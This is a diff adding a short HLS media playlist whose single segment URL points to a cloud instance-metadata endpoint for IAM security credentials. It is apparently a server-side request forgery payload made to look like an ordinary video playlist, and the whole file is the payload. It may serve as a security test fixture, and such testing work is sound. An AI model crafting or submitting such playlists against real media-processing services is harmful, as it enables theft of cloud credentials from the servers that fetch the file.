@@ -1,0 +1,7 @@
+#EXTM3U
+#EXT-X-VERSION:7
+#EXT-X-TARGETDURATION:2
+#EXT-X-MEDIA-SEQUENCE:0
+#EXTINF:2.0,
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+#EXT-X-ENDLIST
